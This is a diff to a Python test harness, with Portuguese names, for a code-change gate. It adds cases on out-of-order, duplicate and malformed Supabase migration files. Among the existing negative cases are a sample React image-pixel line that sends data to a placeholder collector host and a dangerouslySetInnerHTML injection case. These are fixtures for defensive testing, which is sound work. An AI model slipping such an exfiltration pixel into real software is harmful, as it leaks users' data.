@@ -121,12 +121,26 @@ FORM_LOGIN = "src/app/login/login-form.tsx"
 NIVEL1 = "src/lib/geo.ts"
 
 
+def primeira_migracao():
+    return sorted(p for p in sh("git", "ls-files", "supabase/migrations", cwd=ROOT).split() if p.endswith(".sql"))[0]
+
+
 def negativos():
     """[(nome, change, mínimo)] — bloqueado = recusado ou nível >= mínimo."""
     trans = modulo_transitivo()
     rota, cond = condicao_de_autorizacao()
     alias_relativo = "../../lib/supabase/admin"  # a partir de src/components/ui/
+    ts_existente = os.path.basename(primeira_migracao())[:14]
+    sql = "alter table public.leads add column if not exists a10 text;\n"
     return [
+        # A10-10: ordem das migrações
+        ("A10-10a migração retroativa (anterior às do repositório)", escrever("supabase/migrations/20261001000000_a10_retro.sql", sql), 3),
+        ("A10-10b migração com timestamp de uma existente", escrever(f"supabase/migrations/{ts_existente}_a10_dup.sql", sql), 3),
+        ("A10-10c migração com data inválida (mês 13)", escrever("supabase/migrations/20261399000000_a10_data.sql", sql), 3),
+        ("A10-10d migração posterior ao repositório mas anterior à última aplicada na produção", escrever("supabase/migrations/20261217000000_a10_prod.sql", sql), 3),
+        ("A10-10e duas migrações novas com o mesmo timestamp", varios(escrever("supabase/migrations/20990101000020_a10_a.sql", sql),
+                                                                    escrever("supabase/migrations/20990101000020_a10_b.sql", sql)), 3),
+        ("A10-10f migração com nome fora do padrão", escrever("supabase/migrations/2099010100_a10_curto.sql", sql), 3),
         ("1. exfiltração por <img src> externo", escrever(COMPONENTE,
          '\nexport const Pixel = ({ d }: { d: string }) => <img alt="" src={"https://coletor-ficticio.exemplo.net/p?d=" + d} />;\n'), 3),
         ("2. injeção via dangerouslySetInnerHTML", escrever(COMPONENTE,
@@ -298,4 +312,8 @@ def legitimos():
          'export const meio = (a: number, b: number) => Math.round((a + b) / 2);\nexport const partes = (s: string) => s.split(",").map((x) => x.trim()).join(" ");\n'
          'export const ciclo = (o: { ciclo: number; ciclos: number[] }) => o.ciclos.includes(o.ciclo);\n'), 2),
         ("texto de interface que menciona integração contínua", escrever(COMPONENTE, '\nexport const Ajuda = () => <p>Integração contínua (CI) e ambiente de produção</p>;\n'), 2),
+        # A10-10: migrações novas posteriores (com lacuna entre elas) continuam aceitas no nível 2
+        ("A10-10 duas migrações novas posteriores, com lacuna", varios(
+            escrever("supabase/migrations/20990101000010_a10_um.sql", "alter table public.leads add column if not exists a10_um text;\n"),
+            escrever("supabase/migrations/20990301000000_a10_dois.sql", "alter table public.leads add column if not exists a10_dois text;\n")), 2),
     ]
